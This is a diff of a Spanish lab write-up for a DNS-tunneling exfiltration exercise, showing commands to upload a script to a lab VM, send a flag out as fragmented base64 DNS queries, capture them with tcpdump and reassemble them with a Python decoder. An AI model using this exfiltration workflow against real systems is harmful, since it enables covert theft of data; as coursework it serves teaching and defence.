@@ -277,12 +277,7 @@ echo
 
 ## 6. Chop Chop (igual, con más datos por query)
 
-El flag de finn no entra en una sola query DNS, así que cada query lleva un **número de secuencia**
-(`seq-total`) además de los datos — así se puede reordenar y detectar fragmentos faltantes sin
-depender del orden de llegada. El script manda todas las queries con un solo proceso `dig -f`
-(modo batch, lee todas las queries de un archivo) en vez de abrir un proceso `dig` por fragmento —
-mucho más rápido, importante porque el ejecutor corta el script a los **5 segundos** y tu Kali no
-tiene un server DNS real respondiendo (cada query esperaría su timeout si se mandaran una por una).
+📍 **Terminal única — crear `ex.sh`**:
 
 ```bash
 cat > ex.sh << 'EOF'
@@ -326,30 +321,10 @@ EOF
 chmod +x ex.sh
 ```
 
-> Uso `#!/usr/bin/env python3` en vez del `/usb/bin/python3` (typo) que menciona la consigna —
-> chequeá que exista `/usr/bin/python3` en la VM si algo falla con el shebang.
-
-**Paso 0 — probar local primero** (como pide el tip de la consigna), capturando con `tcpdump` a un
-`.pcap` en vez de leer la pantalla:
+📍 **Terminal única — crear el decodificador** (lo vamos a usar tanto en la prueba local como en
+la real):
 
 ```bash
-echo -n "flag de prueba mas largo que una sola etiqueta DNS de 63 caracteres para forzar el split en varios fragmentos" > /tmp/test_flag
-sudo tcpdump -ni lo -s0 -w /tmp/chop_test.pcap 'udp dst port 53' &
-TCPDUMP_PID=$!
-sleep 1
-
-time python3 ex.sh /tmp/test_flag 127.0.0.1
-
-sleep 1
-sudo kill "$TCPDUMP_PID" 2>/dev/null
-sleep 1
-```
-
-Si falta `tshark`: `sudo apt install -y tshark`. Extraer los nombres de query y reconstruir:
-
-```bash
-sudo tshark -r /tmp/chop_test.pcap -Y 'dns.flags.response == 0' -T fields -e dns.qry.name > /tmp/qnames_test.txt
-
 cat > /tmp/g2_chop_decode.py << 'EOF'
 import sys
 import base64
@@ -386,33 +361,50 @@ encoded = "".join(parts[i] for i in range(1, expected + 1))
 encoded += "=" * (-len(encoded) % 4)
 print(base64.urlsafe_b64decode(encoded).decode(errors="replace"))
 EOF
+```
+
+Si falta `tshark`: `sudo apt install -y tshark`.
+
+📍 **Terminal 1 — prueba local**:
+
+```bash
+echo -n "flag de prueba mas largo que una sola etiqueta DNS para forzar el split en varios fragmentos" > /tmp/test_flag
+sudo tcpdump -ni lo -s0 -w /tmp/chop_test.pcap 'udp dst port 53'
+```
+
+📍 **Terminal 2 — prueba local**:
+
+```bash
+python3 ex.sh /tmp/test_flag 127.0.0.1
+```
+
+Cortá el `tcpdump` de la Terminal 1 (Ctrl+C) y decodificá:
+
+```bash
+sudo tshark -r /tmp/chop_test.pcap -Y 'dns.flags.response == 0' -T fields -e dns.qry.name > /tmp/qnames_test.txt
 python3 /tmp/g2_chop_decode.py /tmp/qnames_test.txt
 ```
 
-Si imprime el texto de prueba completo, el mecanismo anda — pasar al real contra la VM:
+Si imprime el texto de prueba completo, pasar al real:
 
-📍 **Terminal 1 — capturar, igual que antes pero apuntando a la interfaz real** (`eth1`, la que da
-a la red de la VM):
+📍 **Terminal 1 — real**:
 
 ```bash
 sudo tcpdump -ni eth1 -s0 -w /tmp/chop.pcap 'udp dst port 53 and dst host 10.168.192.2'
 ```
 
-📍 **Terminal 2 — subir y ejecutar**:
+📍 **Terminal 2 — real**:
 
 ```bash
 httpx -m POST -d user 'finn' -d script "$(base64 -w0 ex.sh)" http://10.168.192.7:80
 ```
 
-Cortá el `tcpdump` (Ctrl+C) y decodificá:
+Cortá el `tcpdump` de la Terminal 1 (Ctrl+C) y decodificá:
 
 ```bash
 sudo tshark -r /tmp/chop.pcap -Y 'dns.flags.response == 0' -T fields -e dns.qry.name > /tmp/qnames.txt
 python3 /tmp/g2_chop_decode.py /tmp/qnames.txt
 ```
-
-> Igual que en el ejercicio 3: si el scenario viene de un soft lockup / recién reiniciado, puede
-> fallar sin que sea culpa del script — reintentar o esperar a que la VM se estabilice.
 
 > **Pregunta de la consigna — nombre de la técnica y prevención**: esto es **exfiltración de datos
 > por túnel de DNS (DNS tunneling)** — usar el campo `QNAME` de consultas DNS legítimas como canal
